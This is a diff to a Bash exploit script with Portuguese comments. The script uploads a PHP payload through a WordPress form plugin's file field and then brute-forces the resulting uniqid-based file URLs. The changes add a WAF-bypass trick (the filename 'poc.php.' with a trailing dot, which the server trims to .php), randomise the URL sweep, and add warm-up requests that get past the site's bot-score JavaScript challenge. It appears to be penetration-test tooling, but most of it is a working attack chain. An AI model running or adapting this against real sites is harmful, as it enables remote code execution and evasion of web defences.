@@ -104,7 +104,10 @@ try_burst(){ # $1=label $2=phone $3=partes $4=emptyfirst(0/1)
   )
   [[ "$4" == "1" ]] && FARGS+=( -F "form_fields[field_57eeea8][]=@/dev/null;filename=" )
   local a
-  for ((a=0;a<$3;a++)); do FARGS+=( -F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=poc.php " ); done
+  # filename poc.php. (PONTO final): escapa a regra WAF \.php$ sem depender do espaco final.
+  # Browser mandava filename="poc.php " ENTRE ASPAS e passava; curl sem aspas -> WAF normaliza -> 403/10.
+  # sanitize_file_name trim ".-_" -> disco = <uniqid>.php limpo (findings #20 documenta o trim).
+  for ((a=0;a<$3;a++)); do FARGS+=( -F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=poc.php." ); done
   local t0 t1 code hdr body
   t0=$(date -u +%s)
   code=$(curl -s --max-time 150 -A "$UA" -D "$OUT/h.txt" -o "$OUT/r.txt" -w '%{http_code}' -X POST "$AJAX" -F "form_fields[field_15bd7d3]=$2" "${FARGS[@]}")
@@ -133,17 +136,21 @@ probe_batch(){
   fi
 }
 HIT_URL=""; HIT_BODY=""
-sweep_prefix(){ # $1=pfx $2=cap -> rc 0=HIT 1=esgotou 2=orcamento
-  local pfx="$1" cap="$2" n=0 drawn=0
-  while (( n < cap )); do
+sweep_prefix(){ # $1=pfx $2=cap -> rc 0=HIT 1=esgotou 2=orcamento | SHUFFLE (banda uniqid: burst = usecs contíguos)
+  local pfx="$1" cap="$2" drawn=0
+  local i; for (( i=0; i<cap; i++ )); do printf '%s%05x.php/\n' "$FORMS$pfx" "$i"; done > "$OUT/master.txt"
+  shuf "$OUT/master.txt" > "$OUT/shufm.txt" 2>/dev/null || sort -R "$OUT/master.txt" > "$OUT/shufm.txt"
+  rm -f "$OUT"/spm_*
+  split -l "$BATCH" -d -a 4 "$OUT/shufm.txt" "$OUT/spm_"
+  log "sweep $pfx: $cap urls embaralhadas"
+  for pf in "$OUT"/spm_*; do
+    [[ -f "$pf" ]] || break
     (( SECONDS > TBUDGET )) && { log "sweep $pfx: orcamento"; return 2; }
-    local end=$(( n + BATCH - 1 )); (( end >= cap )) && end=$(( cap - 1 ))
-    : > "$OUT/b.txt"
-    local i; for (( i=n; i<=end; i++ )); do printf '%s%05x.php/\n' "$FORMS$pfx" "$i" >> "$OUT/b.txt"; done
     local t0=$SECONDS
-    probe_batch "$OUT/b.txt" > "$OUT/res.txt"
+    probe_batch "$pf" > "$OUT/res.txt"
     local dt=$(( SECONDS - t0 ))
-    drawn=$(( drawn + end - n + 1 ))
+    local bs; bs=$(wc -l < "$pf")
+    drawn=$(( drawn + bs ))
     local c200 c404 c000 c429
     c200=$(awk '$1=="200"' "$OUT/res.txt" | wc -l)
     c404=$(awk '$1=="404"' "$OUT/res.txt" | wc -l)
@@ -157,22 +164,25 @@ sweep_prefix(){ # $1=pfx $2=cap -> rc 0=HIT 1=esgotou 2=orcamento
         if [[ "$body" == *RVG-POC* ]]; then HIT_URL="$u"; HIT_BODY="$body"; log "HIT em $u (prefixo $pfx drawn=$drawn)"; return 0; fi
       done < "$OUT/res.txt"
     fi
-    log "sweep $pfx $n-$end drawn=$drawn ${dt}s 200=$c200 404=$c404 r000=$c000 r429=$c429"
+    log "sweep $pfx drawn=$drawn/$cap ${dt}s 200=$c200 404=$c404 r000=$c000 r429=$c429"
     local min_dt=2
     (( dt < min_dt )) && sleep $(( min_dt - dt ))
-    n=$(( end + 1 ))
   done
   return 1
 }
 
 # ---------- fluxo principal ----------
 log "=== SPRINT START ==="
+# warm-up de bot score: 1o POST de IP fresco cai no jschallenge (403/787 dos sprints v3/v4 e probe-crit)
+for ((w=0;w<12;w++)); do curl -s -o /dev/null --max-time 15 -A "$UA" "$BASE/"; done
+for ((w=0;w<6;w++)); do curl -s -o /dev/null --max-time 15 -A "$UA" "${FORMS}index.php/"; done
+log "warm-up: 18 GETs concluidos"
 OK=0
 # diag2 T7: phones que PASSAM = 62-99999-9999 | 62.99999-9999 | 6299999999 | 999999999 | +5562999999999
 #           reprovam = parenteses/espaços. Parte vazia MORTA (suspect nº1 do 400/"0" do sprint v1).
-try_burst "v1-dash400"   "62-99999-9999"  400 0 && OK=1
-(( OK )) || try_burst "v2-dot400"   "62.99999-9999" 400 0 && OK=1
-(( OK )) || try_burst "v3-d10-400"  "6299999999"    400 0 && OK=1
+try_burst "v1-dash120"   "62-99999-9999"  120 0 && OK=1
+(( OK )) || try_burst "v2-dot120"   "62.99999-9999" 120 0 && OK=1
+(( OK )) || try_burst "v3-d10-120"  "6299999999"    120 0 && OK=1
 (( OK )) || try_burst "v4-dash40"   "62-99999-9999"  40 0 && OK=1
 (( OK )) || try_burst "v5-e164"     "+5562999999999" 40 0 && OK=1
 (( OK )) || try_burst "v6-d9"       "999999999"      40 0 && OK=1
